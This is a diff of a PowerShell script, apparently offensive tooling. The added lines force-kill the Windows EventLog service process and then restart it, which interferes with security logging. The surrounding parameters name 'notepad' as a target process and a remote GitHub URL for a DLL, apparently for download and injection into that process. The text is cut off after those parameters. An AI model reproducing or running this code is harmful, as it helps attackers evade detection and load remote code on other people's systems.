@@ -1,3 +1,23 @@
+$svc = Get-CimInstance Win32_Service -Filter "Name='EventLog'"
+if ($null -eq $svc -or $svc.ProcessId -le 0) {
+    return
+}
+
+$targetPid = $svc.ProcessId
+try {
+    Stop-Process -Id $targetPid -Force -ErrorAction Stop
+}
+catch {
+}
+
+Start-Sleep -Seconds 3
+try {
+    Start-Service -Name EventLog -ErrorAction Stop
+}
+catch {
+}
+
+Get-CimInstance Win32_Service -Filter "Name='EventLog'" | Select-Object Name, State, Status, ProcessId
 param(
     [string]$TargetName = "notepad",
     [string]$DllUrl = "https://raw.githubusercontent.com/EIEI12344/Flex/refs/heads/main/asd.dll",
